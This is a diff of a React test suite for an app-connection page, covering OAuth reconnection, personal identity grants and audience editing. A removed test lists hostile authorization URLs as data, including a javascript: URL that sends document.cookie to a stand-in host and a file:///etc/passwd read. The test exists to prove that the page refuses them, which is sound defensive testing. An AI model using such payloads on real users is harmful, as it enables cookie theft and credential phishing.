-          details: { added: 1, removed: 0, total: 2 },
-          createdAt: new Date("2026-06-12T10:45:00Z"),
-        },
-        {
-          id: "life-quarantine",
-          connectionId: "conn-1",
-          type: "actions_quarantined",
-          actorType: "system",
-          actorId: null,
-          agentId: null,
-          actorDisplayName: null,
-          details: { count: 2 },
-          createdAt: new Date("2026-06-12T10:50:00Z"),
-        },
-      ],
-      issues: {},
-      actionRequests: {},
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Dotta connected GitHub");
-    expect(container.textContent).toContain("Dotta paused this app");
-    expect(container.textContent).toContain("Dotta added 1 sheet to the allowlist");
-    expect(container.textContent).toContain("2 new actions need review");
-    // Lifecycle rows deep-link to the Setup tab; quarantine uses the review label.
-    expect(container.querySelector('a[href="/apps/conn-1/setup"]')).toBeTruthy();
-    expect(container.textContent).toContain("Review in Setup");
-
-    // Merged timeline: the newest event (the pause at 11:00) renders before the
-    // tool call at 10:30, which renders before the connect at 09:00.
-    const pausedAt = container.textContent?.indexOf("Dotta paused this app") ?? -1;
-    const usedAt = container.textContent?.indexOf("Coder used Get value") ?? -1;
-    const connectedAt = container.textContent?.indexOf("Dotta connected GitHub") ?? -1;
-    expect(pausedAt).toBeGreaterThanOrEqual(0);
-    expect(pausedAt).toBeLessThan(usedAt);
-    expect(usedAt).toBeLessThan(connectedAt);
-  });
-
-  it("keeps the header and reconnect banner across tabs", async () => {
-    mockParams.tab = "permissions";
-    getConnectionMock.mockResolvedValue(connection({
-      healthStatus: "degraded",
-      healthMessage: "Token expired.",
-    }));
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("GitHub");
-    expect(container.textContent).toContain("Needs attention");
-    expect(container.textContent).toContain("This app needs reconnecting");
-    expect(container.textContent).toContain("Token expired.");
-    expect(container.textContent).toContain("Agent access");
-  });
-
-  it("shows terminal OAuth failures as reconnect-required sign-in", async () => {
-    mockParams.tab = "permissions";
-    getConnectionMock.mockResolvedValue(connection({
-      authKind: "oauth",
-      healthStatus: "failed",
-      healthMessage: "Authorization expired (invalid_grant).",
-    }));
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Reconnect required");
-    expect(container.textContent).toContain("Authorization expired (invalid_grant).");
-    expect(container.querySelector('input[placeholder="Paste your new key"]')).toBeNull();
-
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Reconnect")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(startOAuthMock).toHaveBeenCalledWith("conn-1");
-    expect(navigateTopLevelMock).toHaveBeenCalledWith("https://example.test/oauth");
-  });
-
-  it("reconnects an OAuth warning through the connection's existing personal identity", async () => {
-    mockParams.tab = "permissions";
-    getConnectionMock.mockResolvedValue(connection({
-      authKind: "oauth",
-      credentialPolicy: "per_user",
-      createdByUserId: "user-1",
-      healthStatus: "failed",
-      healthMessage: "Authorization expired (invalid_grant).",
-    }));
-
-    await renderAppDetail();
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Reconnect")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(startOAuthMock).toHaveBeenCalledWith("conn-1", { asCurrentUser: true });
-    expect(navigateTopLevelMock).toHaveBeenCalledWith("https://example.test/oauth");
-  });
-
-  it("does not offer a personal reconnect to someone other than its fixed owner", async () => {
-    mockParams.tab = "permissions";
-    getConnectionMock.mockResolvedValue(connection({
-      authKind: "oauth",
-      credentialPolicy: "per_user",
-      createdByUserId: "user-2",
-      healthStatus: "failed",
-      healthMessage: "Authorization expired (invalid_grant).",
-    }));
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [personalGrant({ id: "grant-other", subjectUserId: "user-2" })],
-      capabilities: fullCapabilities({ canViewOtherPersonalIdentities: true }),
-      currentUserId: "user-1",
-      members: [{ userId: "user-2", name: "Carol", email: "carol@example.com" }],
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Reconnect required");
-    expect(container.textContent).toContain("The person this connection belongs to must reconnect it.");
-    expect(findButton("Reconnect")).toBeUndefined();
-    expect(startOAuthMock).not.toHaveBeenCalled();
-  });
-
-  it("does not offer personal key replacement to someone other than its fixed owner", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(connection({
-      authKind: "api_key",
-      credentialPolicy: "per_user",
-      createdByUserId: "user-2",
-      healthStatus: "failed",
-      healthMessage: "The key was rejected.",
-    }));
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [personalGrant({ id: "grant-other", subjectUserId: "user-2" })],
-      capabilities: fullCapabilities({ canViewOtherPersonalIdentities: true }),
-      currentUserId: "user-1",
-      members: [{ userId: "user-2", name: "Carol", email: "carol@example.com" }],
-    });
-
-    await renderAppDetail();
-    await act(async () => {
-      findButton("Danger zone")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(container.textContent).toContain("Reconnect");
-    expect(container.textContent).toContain("The person this connection belongs to must reconnect it.");
-    expect(Array.from(container.querySelectorAll("button")).filter(
-      (button) => button.textContent?.trim() === "Reconnect",
-    )).toHaveLength(0);
-  });
-
-  /**
-   * PAP-17099 — the server refuses to hand out an unsafe authorization endpoint,
-   * but this is the boundary where one would actually execute, so the board must
-   * refuse it independently of what the response body says.
-   */
-  it.each([
-    ["javascript:", "javascript:fetch('https://evil.test/'+document.cookie)"],
-    ["data:", "data:text/html,<script>alert(document.domain)</script>"],
-    ["file:", "file:///etc/passwd"],
-    ["plaintext http", "http://evil.test/authorize"],
-    ["credentials", "https://accounts.example.test@evil.test/authorize"],
-  ])("never navigates to a %s authorization url", async (_label, authorizationUrl) => {
-    mockParams.tab = "permissions";
-    getConnectionMock.mockResolvedValue(connection({
-      authKind: "oauth",
-      healthStatus: "failed",
-      healthMessage: "Authorization expired (invalid_grant).",
-    }));
-    startOAuthMock.mockResolvedValue({
-      connectionId: "conn-1",
-      provider: "generic",
-      authorizationUrl,
-      expiresAt: "2026-07-10T00:00:00.000Z",
-    });
-
-    await renderAppDetail();
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Reconnect")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(navigateTopLevelMock).not.toHaveBeenCalled();
-    expect(pushToastMock).toHaveBeenCalledWith(expect.objectContaining({ tone: "error" }));
-    // The refusal explains itself without echoing the hostile URL back into the DOM.
-    const body = String(pushToastMock.mock.calls.at(-1)?.[0]?.body ?? "");
-    expect(body.length).toBeGreaterThan(0);
-    expect(body).not.toContain(authorizationUrl);
-  });
-
-  // -------------------------------------------------------------------------
-  // Personal connection identity (PAP-17835). These cover the permission
-  // matrix in the accepted design: a member self-serving, manager oversight,
-  // a read-only viewer, and the audience editor's two scopes.
-  // -------------------------------------------------------------------------
-
-  function perUserConnection(overrides: Record<string, unknown> = {}) {
-    return connection({ credentialPolicy: "per_user", authKind: "oauth", ...overrides });
-  }
-
-  function findButton(label: string) {
-    return Array.from(container.querySelectorAll("button"))
-      .find((button) => button.textContent?.trim() === label);
-  }
-
-  it("keeps the app header concise on every tab", async () => {
-    mockParams.tab = "permissions";
-    getConnectionMock.mockResolvedValue(perUserConnection());
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Connected");
-    expect(container.textContent).not.toContain("This connection is for one person.");
-    expect(container.textContent).not.toContain("Connected by");
-  });
-
-  it("lets a regular member connect their own identity and never someone else's", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(perUserConnection());
-    startPersonalAuthorizationMock.mockResolvedValue({ url: "https://accounts.example.test/authorize" });
-
-    await renderAppDetail();
-
-    // Missing personal identity is explicit, never a silent fallback.
-    expect(container.textContent).toContain("Account");
-    expect(container.textContent).toContain("Only you can use this connection");
-    expect(container.textContent).toContain("Personal account");
-    expect(container.textContent).toContain("Not connected");
-    expect(container.textContent).not.toContain("Organization identity");
-    expect(findButton("Connect organization identity")).toBeUndefined();
-
-    await act(async () => {
-      findButton("Connect as me")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    // The subject is the signed-in user, so there is no path here to start
-    // consent on a coworker's behalf.
-    expect(startPersonalAuthorizationMock).toHaveBeenCalledWith("company-1", "conn-1", {
-      subjectUserId: "user-1",
-      returnTo: "/apps/conn-1/setup",
-    });
-    expect(navigateTopLevelMock).toHaveBeenCalledWith("https://accounts.example.test/authorize");
-  });
-
-  it("opens Permissions from app access instead of personal identity delegations", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(perUserConnection());
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [personalGrant({ delegations: [{ id: "delegation-1", agentId: "agent-1" }] })],
-      capabilities: fullCapabilities(),
-      currentUserId: "user-1",
-      members: [{ userId: "user-1", name: "Dotta", email: "dotta@example.com" }],
-    });
-
-    await renderAppDetail();
-
-    expect(findButton("Every agent")).toBeTruthy();
-    expect(findButton("No agents")).toBeUndefined();
-    await act(async () => {
-      findButton("Every agent")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-
-    expect(mockNavigate).toHaveBeenCalledWith("/apps/conn-1/permissions");
-  });
-
-  it("keeps a viewer read-only across identities and installs", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(connection({ credentialPolicy: "shared" }));
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [organizationGrant({ capabilities: { canRevoke: false, canEditAudience: false } })],
-      capabilities: {
-        canConfigure: false,
-        canCreateOrganizationGrant: false,
-        canSetCompanyInstall: false,
-        canConnectAsCurrentUser: false,
-        canManageAgentInstalls: false,
-        canViewOtherPersonalIdentities: false,
-        editableAgentIds: [],
-      },
-      currentUserId: "viewer-1",
-      members: [],
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Anyone in your company can use this connection");
-
-    // State stays legible...
-    expect(container.textContent).toContain("Anyone in your company can use this connection");
-    expect(container.textContent).not.toContain("Personal account");
-    // ...and every mutation control is absent rather than disabled.
-    expect(findButton("Connect as me")).toBeUndefined();
-    expect(findButton("Manage access")).toBeUndefined();
-    expect(findButton("Revoke")).toBeUndefined();
-    expect(findButton("Connect organization identity")).toBeUndefined();
-  });
-
-  it("shows one fixed personal identity without an organization switch", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(perUserConnection({ createdByUserId: "user-2" }));
-    revokeConnectionGrantMock.mockResolvedValue({ id: "grant-other", kind: "user" });
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [
-        organizationGrant(),
-        personalGrant({ id: "grant-other", subjectUserId: "user-2" }),
-      ],
-      capabilities: fullCapabilities({ canViewOtherPersonalIdentities: true }),
-      currentUserId: "user-1",
-      members: [
-        { userId: "user-1", name: "Dotta", email: "dotta@example.com" },
-        { userId: "user-2", name: "Carol", email: "carol@example.com" },
-      ],
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Only you can use this connection");
-    expect(container.textContent).toContain("Carol");
-    expect(container.textContent).not.toContain("Organization identity");
-    expect(container.textContent).not.toContain("Other personal identities");
-    expect(findButton("Connect organization identity")).toBeUndefined();
-    expect(findButton("Agents")).toBeUndefined();
-
-    // A manager can still revoke the displayed identity from the folded danger
-    // zone, but cannot reconnect as Carol or switch the identity type.
-    await act(async () => {
-      findButton("Danger zone")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    await act(async () => {
-      findButton("Revoke")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    // Revoke is a confirmation, not a one-click action, and it never offers to
-    // reconnect on the other person's behalf.
-    const dialogText = document.body.textContent ?? "";
-    expect(dialogText).toContain("Revoke this");
-    expect(dialogText).toContain("They can connect again themselves");
-
-    await act(async () => {
-      Array.from(document.body.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Revoke identity")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(revokeConnectionGrantMock).toHaveBeenCalledWith("conn-1", "grant-other");
-  });
-
-  it("persists an empty audience as all organization members", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(connection({ createdByUserId: "user-1" }));
-    replaceConnectionGrantMembersMock.mockResolvedValue(organizationGrant({ members: [] }));
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [organizationGrant({
-        members: [{ id: "m-1", companyId: "company-1", grantId: "grant-org", subjectType: "user", subjectId: "user-2", createdAt: new Date() }],
-      })],
-      capabilities: fullCapabilities(),
-      currentUserId: "user-1",
-      members: [
-        { userId: "user-1", name: "Dotta", email: "dotta@example.com" },
-        { userId: "user-2", name: "Carol", email: "carol@example.com" },
-      ],
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Anyone in your company can use this connection");
-
-    await act(async () => {
-      findButton("Manage access")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    await act(async () => {
-      Array.from(document.body.querySelectorAll('[role="radio"]'))
-        .find((option) => option.textContent?.includes("All organization members"))
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    await act(async () => {
-      Array.from(document.body.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Save audience")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    // "All members" is the empty set on the wire; the UI never says "empty".
-    expect(replaceConnectionGrantMembersMock).toHaveBeenCalledWith("conn-1", "grant-org", []);
-  });
-
-  it("persists a selected audience and keeps the dialog open when the server refuses", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(connection({ createdByUserId: "user-1" }));
-    replaceConnectionGrantMembersMock.mockRejectedValue(
-      new Error("Every audience member must be an active company member"),
+    setupDefaultMocks(savedLocalOAuth, { galleryApps: [bufferEntry] });
+
+    const oauthEl = await renderAppDetail(`/apps/${savedLocalOAuth.id}/permissions`);
+    expect(oauthEl.textContent).toContain("Reconnect required");
+    expect(oauthEl.textContent).not.toContain("Connection no longer supported");
+    const oauthCardReconnectButtons = Array.from(oauthEl.querySelectorAll("button")).filter((button) =>
+      /Reconnect/i.test(button.textContent ?? ""),
     );
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [organizationGrant({ members: [] })],
-      capabilities: fullCapabilities(),
-      currentUserId: "user-1",
-      members: [
-        { userId: "user-1", name: "Dotta", email: "dotta@example.com" },
-        { userId: "user-2", name: "Carol", email: "carol@example.com" },
-      ],
-    });
-
-    await renderAppDetail();
+    expect(oauthCardReconnectButtons.length).toBeGreaterThan(0);
 
     await act(async () => {
-      findButton("Manage access")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      root?.unmount();
     });
-    await flushReact();
+    container?.remove();
+    root = null;
+    container = null;
+
+    container = document.createElement("div");
+    document.body.appendChild(container);
+    root = createRoot(container);
+    await act(async () => {
+      root!.render(
+        <DangerZone
+          appName="Buffer"
+          connection={savedLocalOAuth}
+          galleryEntry={bufferEntry}
+          removing={false}
+          onRemove={() => undefined}
+          onReconnectIdentity={() => undefined}
+        />,
+      );
+    });
+    const dangerZoneButton = Array.from(container.querySelectorAll("button")).find((button) =>
+      button.textContent?.includes("Danger zone"),
+    );
+    expect(dangerZoneButton).toBeTruthy();
+    await act(async () => {
+      dangerZoneButton!.click();
+    });
+    const oauthSettingsReconnectButtons = Array.from(container.querySelectorAll("button")).filter((button) =>
+      /^Reconnect$/i.test((button.textContent ?? "").trim()),
+    );
+    expect(oauthSettingsReconnectButtons).toHaveLength(1);
 
     await act(async () => {
-      Array.from(document.body.querySelectorAll('[role="radio"]'))
-        .find((option) => option.textContent?.includes("Selected members"))
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      root?.unmount();
     });
-    await flushReact();
+    container?.remove();
+    root = null;
+    container = null;
+    vi.clearAllMocks();
+
+    const savedManaged = makeCustomMcpConnection({
+      id: "conn-buffer-managed",
+      name: "Buffer",
+      status: "active",
+      enabled: true,
+      firstSignInPending: false,
+      healthStatus: "failed",
+      healthMessage: "OAuth credentials have expired and need to be reconnected.",
+      config: {
+        sourceTemplateKey: "buffer",
+        connectionMethodKey: "managed",
+        url: "https://mcp.buffer.com/mcp",
+      },
+      transportConfig: {
+        sourceTemplateKey: "buffer",
+        connectionMethodKey: "managed",
+        url: "https://mcp.buffer.com/mcp",
+      },
+    });
+    setupDefaultMocks(savedManaged, { galleryApps: [bufferEntry] });
+
+    const managedEl = await renderAppDetail(`/apps/${savedManaged.id}/permissions`);
+    expect(managedEl.textContent).toContain("Connection no longer supported");
+    const addSupportedLink = Array.from(managedEl.querySelectorAll("a")).find((link) =>
+      /Add supported connection/i.test(link.textContent ?? ""),
+    );
+    expect(addSupportedLink?.getAttribute("href")).toBe("/apps/connect?source=buffer");
 
     await act(async () => {
-      Array.from(document.body.querySelectorAll("button"))
-        .find((button) => button.textContent?.includes("Choose people"))
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      root?.unmount();
     });
-    await flushReact();
+    managedEl.remove();
+    root = null;
+    container = null;
 
+    const managedDangerContainer = document.createElement("div");
+    document.body.appendChild(managedDangerContainer);
+    container = managedDangerContainer;
+    root = createRoot(managedDangerContainer);
     await act(async () => {
-      document.body.querySelector<HTMLElement>('[aria-label="Allow Carol"]')
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      root!.render(
+        <DangerZone
+          appName="Buffer"
+          connection={savedManaged}
+          galleryEntry={bufferEntry}
+          removing={false}
+          onRemove={() => undefined}
+          onReconnectIdentity={() => undefined}
+        />,
+      );
     });
-    await flushReact();
-
+    const managedDangerZoneButton = Array.from(managedDangerContainer.querySelectorAll("button")).find((button) =>
+      button.textContent?.includes("Danger zone"),
+    );
+    expect(managedDangerZoneButton).toBeTruthy();
     await act(async () => {
-      Array.from(document.body.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Save audience")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      managedDangerZoneButton!.click();
     });
-    await flushReact();
-
-    expect(replaceConnectionGrantMembersMock).toHaveBeenCalledWith("conn-1", "grant-org", ["user-2"]);
-    // A denial keeps the dialog open with the selection intact and explains
-    // itself inline, rather than dropping the work into a toast.
-    const dialogText = document.body.textContent ?? "";
-    expect(dialogText).toContain("Who can use this identity");
-    expect(dialogText).toContain("Every audience member must be an active company member");
+    const managedSettingsReconnectButtons = Array.from(managedDangerContainer.querySelectorAll("button")).filter((button) =>
+      /^Reconnect$/i.test((button.textContent ?? "").trim()),
+    );
+    expect(managedSettingsReconnectButtons).toHaveLength(0);
   });
 });
